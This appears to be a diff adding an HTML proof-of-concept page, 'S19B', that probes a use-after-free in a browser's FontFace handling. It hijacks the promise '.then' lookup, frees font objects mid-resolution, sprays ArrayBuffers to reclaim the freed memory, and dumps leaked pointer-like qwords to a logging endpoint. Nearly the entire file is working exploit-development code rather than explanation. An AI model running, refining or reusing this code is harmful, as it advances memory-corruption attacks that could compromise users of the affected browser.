@@ -1,0 +1,443 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S19B</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+function hexqword(u8,off){if(off+8>u8.length)return "--------";var h="";for(var i=off+7;i>=off;i--)h+=hexbyte(u8[i]);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S19B: FontFace.load() .then UAF (fixed) ===");
+S("running...");
+
+// KEY FIX: Use face.load() which returns Promise<FontFace>
+// When Promise resolves with FontFace object, resolution algorithm
+// checks "does resolved value have .then?" -> YES (our getter)
+// Getter fires INSIDE Promise resolution chain
+
+probeA();
+}
+
+// ====== PROBE A: face.load() triggers .then getter ======
+function probeA(){
+  L("--- A: face.load() + .then getter ---");
+  try{
+    // Create JS FontFace and add to document
+    var face=new FontFace("ThenTestA","url(/test.ttf)");
+    document.fonts.add(face);
+    L("A: FontFace added, status="+face.status);
+
+    var aTriggered=false;
+    var sprayABs=null;
+
+    // Define .then getter on FontFace.prototype
+    // Promise<FontFace>.resolve(face) -> checks face.then -> OUR GETTER
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(aTriggered) return undefined;
+        aTriggered=true;
+        L("A: *** .then GETTER FIRED! ***");
+
+        // Remove face from document.fonts
+        document.fonts.delete(face);
+        L("A: face deleted from fonts, size="+document.fonts.size);
+
+        // Force layout to flush pending destruction
+        var dummy=document.body.offsetHeight;
+
+        // Null reference to allow GC
+        face=null;
+
+        // Aggressive GC
+        for(var r=0;r<5;r++){
+          for(var i=0;i<300;i++) new ArrayBuffer(4096);
+        }
+
+        // Spray across multiple size classes to reclaim freed CSSFontFace
+        sprayABs={};
+        var sizes=[64,96,128,160,192,224,256,320,384,512];
+        for(var si=0;si<sizes.length;si++){
+          var sz=sizes[si];
+          var arr=[];
+          for(var i=0;i<20;i++){
+            var ab=new ArrayBuffer(sz);
+            var v=new Uint8Array(ab);
+            for(var j=0;j<sz;j++) v[j]=0xAA;
+            arr.push(ab);
+          }
+          sprayABs[sz]=arr;
+        }
+        L("A: sprayed "+sizes.length+"x20 buffers in getter");
+
+        return undefined; // Not thenable
+      },
+      configurable:true,
+      enumerable:false
+    });
+
+    // THIS IS THE KEY: face.load() returns Promise<FontFace>
+    // When font loads, Promise resolves with `face` object
+    // Resolution algorithm checks face.then -> our getter fires!
+    face.load();
+    L("A: face.load() called");
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("A: triggered="+aTriggered);
+
+      if(!aTriggered){L("A: getter never fired");probeB();return;}
+      if(!sprayABs){L("A: no spray");probeB();return;}
+
+      var totalHits=0;
+      for(var sz in sprayABs){
+        var arr=sprayABs[sz];
+        for(var i=0;i<arr.length;i++){
+          var u8=new Uint8Array(arr[i]);
+          var hit=false;
+          for(var j=0;j<u8.length;j++){
+            if(u8[j]!==0xAA){hit=true;break;}
+          }
+          if(hit){
+            totalHits++;
+            L("A: *** HIT sz="+sz+" i="+i+" ***");
+            // Dump all qwords
+            for(var off=0;off<parseInt(sz)&&off<128;off+=8){
+              var qw=hexqword(u8,off);
+              var tag="";
+              // Check for pointer-like values
+              var hi=u8[off+7],hi2=u8[off+6],hi3=u8[off+5];
+              if(hi===0x00&&hi2===0x00&&hi3>=0x01) tag=" *** PTR?";
+              if(hi===0x00&&hi2>=0x7f) tag=" *** HEAP PTR?";
+              L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+qw+tag);
+            }
+          }
+        }
+      }
+      L("A: totalHits="+totalHits);
+      probeB();
+    },300);
+  }catch(e){L("A: err: "+e.message);delete FontFace.prototype.then;probeB();}
+}
+
+// ====== PROBE B: Same but with CSS @font-face + style removal ======
+function probeB(){
+  L("--- B: CSS @font-face + face.load() + .then ---");
+  try{
+    var styleB=document.createElement("style");
+    styleB.textContent="@font-face{font-family:'ThenTestB';src:url(/test.ttf);}";
+    document.head.appendChild(styleB);
+
+    // Also add JS face with same family to get a reference
+    var faceB=new FontFace("ThenTestB","url(/test.ttf)");
+    document.fonts.add(faceB);
+    L("B: CSS style + JS face added");
+
+    var bTriggered=false;
+    var bSpray=null;
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(bTriggered) return undefined;
+        bTriggered=true;
+        L("B: *** .then GETTER FIRED! ***");
+
+        // Remove BOTH CSS style and JS face
+        try{document.head.removeChild(styleB);}catch(e){}
+        try{document.fonts.delete(faceB);}catch(e){}
+        document.fonts.forEach(function(f){
+          try{document.fonts.delete(f);}catch(e){}
+        });
+        document.body.offsetHeight;
+        styleB=null;faceB=null;
+
+        // GC pressure
+        for(var r=0;r<5;r++){
+          for(var i=0;i<300;i++) new ArrayBuffer(4096);
+        }
+
+        // Spray
+        bSpray=[];
+        var sizes=[128,160,192,224,256];
+        for(var si=0;si<sizes.length;si++){
+          for(var i=0;i<30;i++){
+            var ab=new ArrayBuffer(sizes[si]);
+            var v=new Uint8Array(ab);
+            for(var j=0;j<sizes[si];j++) v[j]=0xBB;
+            bSpray.push({ab:ab,u8:v,sz:sizes[si]});
+          }
+        }
+        L("B: sprayed 150 buffers");
+        return undefined;
+      },
+      configurable:true
+    });
+
+    // Load the JS face — triggers .then when resolved
+    faceB.load();
+    L("B: faceB.load() called");
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("B: triggered="+bTriggered);
+      if(!bTriggered||!bSpray){probeC();return;}
+
+      var hits=0;
+      for(var i=0;i<bSpray.length;i++){
+        var u8=bSpray[i].u8;
+        var hit=false;
+        for(var j=0;j<u8.length;j++){if(u8[j]!==0xBB){hit=true;break;}}
+        if(hit){
+          hits++;
+          L("B: *** HIT i="+i+" sz="+bSpray[i].sz+" ***");
+          for(var off=0;off<Math.min(bSpray[i].sz,128);off+=8){
+            var qw=hexqword(u8,off);
+            var hi=u8[off+7],hi2=u8[off+6];
+            var tag=(hi===0x00&&hi2>=0x01)?" *** PTR":"";
+            L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+qw+tag);
+          }
+          if(hits>=3)break;
+        }
+      }
+      L("B: hits="+hits);
+      probeC();
+    },300);
+  }catch(e){L("B: err: "+e.message);delete FontFace.prototype.then;probeC();}
+}
+
+// ====== PROBE C: face.loaded promise (already resolves with FontFace) ======
+function probeC(){
+  L("--- C: face.loaded + .then getter ---");
+  try{
+    var faceC=new FontFace("ThenTestC","url(/test.ttf)");
+    document.fonts.add(faceC);
+
+    var cTriggered=false;
+    var cSpray=null;
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(cTriggered) return undefined;
+        cTriggered=true;
+        L("C: *** .then GETTER FIRED from .loaded! ***");
+
+        document.fonts.delete(faceC);
+        document.body.offsetHeight;
+        faceC=null;
+
+        for(var r=0;r<3;r++){
+          for(var i=0;i<200;i++) new ArrayBuffer(4096);
+        }
+
+        cSpray=[];
+        for(var i=0;i<40;i++){
+          var ab=new ArrayBuffer(192);
+          var v=new Uint8Array(ab);
+          for(var j=0;j<192;j++) v[j]=0xCC;
+          cSpray.push({ab:ab,u8:v});
+        }
+        L("C: sprayed 40x192");
+        return undefined;
+      },
+      configurable:true
+    });
+
+    // Start loading, then access .loaded
+    faceC.load();
+
+    // .loaded returns a Promise<FontFace> that also triggers .then check
+    faceC.loaded.then(function(){
+      L("C: .loaded.then callback");
+    }).catch(function(e){L("C: .loaded catch: "+e);});
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("C: triggered="+cTriggered);
+      if(!cTriggered||!cSpray){probeD();return;}
+      var hits=0;
+      for(var i=0;i<cSpray.length;i++){
+        var u8=cSpray[i].u8;
+        for(var j=0;j<u8.length;j++){
+          if(u8[j]!==0xCC){
+            hits++;
+            L("C: *** HIT i="+i+" ***");
+            for(var off=0;off<128;off+=8) L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+hexqword(u8,off));
+            break;
+          }
+        }
+        if(hits>=2)break;
+      }
+      L("C: hits="+hits);
+      probeD();
+    },300);
+  }catch(e){L("C: err: "+e.message);delete FontFace.prototype.then;probeD();}
+}
+
+// ====== PROBE D: Multiple faces + .then on each resolution ======
+function probeD(){
+  L("--- D: multiple faces + .then ---");
+  try{
+    var faces=[];
+    for(var i=0;i<5;i++){
+      var f=new FontFace("MultiTest"+i,"url(/test.ttf)");
+      document.fonts.add(f);
+      faces.push(f);
+    }
+    L("D: added 5 faces");
+
+    var dCount=0;
+    var dSpray=null;
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        dCount++;
+        L("D: .then getter #"+dCount);
+        if(dCount===1){
+          // On first trigger, free ALL faces
+          for(var i=0;i<faces.length;i++){
+            try{document.fonts.delete(faces[i]);}catch(e){}
+          }
+          document.body.offsetHeight;
+          faces=[];
+          L("D: deleted all faces");
+
+          for(var r=0;r<3;r++){
+            for(var i=0;i<200;i++) new ArrayBuffer(4096);
+          }
+
+          dSpray=[];
+          for(var i=0;i<50;i++){
+            var ab=new ArrayBuffer(192);
+            var v=new Uint8Array(ab);
+            for(var j=0;j<192;j++) v[j]=0xDD;
+            dSpray.push({ab:ab,u8:v});
+          }
+          L("D: sprayed 50x192");
+        }
+        return undefined;
+      },
+      configurable:true
+    });
+
+    // Load all faces
+    for(var i=0;i<faces.length;i++){
+      faces[i].load();
+    }
+    L("D: all 5 loads started");
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("D: triggerCount="+dCount);
+      if(!dSpray){probeE();return;}
+      var hits=0;
+      for(var i=0;i<dSpray.length;i++){
+        var u8=dSpray[i].u8;
+        for(var j=0;j<u8.length;j++){
+          if(u8[j]!==0xDD){
+            hits++;
+            L("D: *** HIT i="+i+" ***");
+            for(var off=0;off<128;off+=8){
+              var qw=hexqword(u8,off);
+              var hi=u8[off+7],hi2=u8[off+6];
+              L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+qw+((hi===0&&hi2>=1)?" ***PTR":""));
+            }
+            break;
+          }
+        }
+        if(hits>=3)break;
+      }
+      L("D: hits="+hits);
+      probeE();
+    },500);
+  }catch(e){L("D: err: "+e.message);delete FontFace.prototype.then;probeE();}
+}
+
+// ====== PROBE E: Getter returns function (true thenable) ======
+function probeE(){
+  L("--- E: .then getter returns function (thenable trap) ---");
+  try{
+    var faceE=new FontFace("ThenTestE","url(/test.ttf)");
+    document.fonts.add(faceE);
+
+    var eTriggered=false;
+    var eSpray=null;
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(eTriggered) return undefined;
+        eTriggered=true;
+        L("E: *** .then getter FIRED, returning function! ***");
+
+        // Return a FUNCTION so the FontFace is treated as a real thenable
+        // The engine will call face.then(resolve, reject)
+        // Inside, we destroy everything
+        return function(resolve,reject){
+          L("E: .then() CALLED with resolve/reject!");
+
+          document.fonts.delete(faceE);
+          document.body.offsetHeight;
+          faceE=null;
+
+          for(var r=0;r<3;r++){
+            for(var i=0;i<200;i++) new ArrayBuffer(4096);
+          }
+
+          eSpray=[];
+          for(var i=0;i<50;i++){
+            var ab=new ArrayBuffer(192);
+            var v=new Uint8Array(ab);
+            for(var j=0;j<192;j++) v[j]=0xEE;
+            eSpray.push({ab:ab,u8:v});
+          }
+          L("E: freed + sprayed 50x192");
+
+          // Call resolve to continue promise chain
+          // This may cause engine to write to freed FontFace memory!
+          resolve(undefined);
+        };
+      },
+      configurable:true
+    });
+
+    faceE.load();
+    L("E: faceE.load() called");
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("E: triggered="+eTriggered);
+      if(!eSpray){finish();return;}
+      var hits=0;
+      for(var i=0;i<eSpray.length;i++){
+        var u8=eSpray[i].u8;
+        for(var j=0;j<u8.length;j++){
+          if(u8[j]!==0xEE){
+            hits++;
+            L("E: *** HIT i="+i+" ***");
+            for(var off=0;off<128;off+=8){
+              var qw=hexqword(u8,off);
+              var hi=u8[off+7],hi2=u8[off+6];
+              L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+qw+((hi===0&&hi2>=1)?" ***PTR":""));
+            }
+            break;
+          }
+        }
+        if(hits>=3)break;
+      }
+      L("E: hits="+hits);
+      finish();
+    },500);
+  }catch(e){L("E: err: "+e.message);delete FontFace.prototype.then;finish();}
+}
+
+function finish(){
+  S("ALL DONE");
+  L("=== S19B DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s19b"}');}catch(e){}
+}
+</script>
+</body>
+</html>
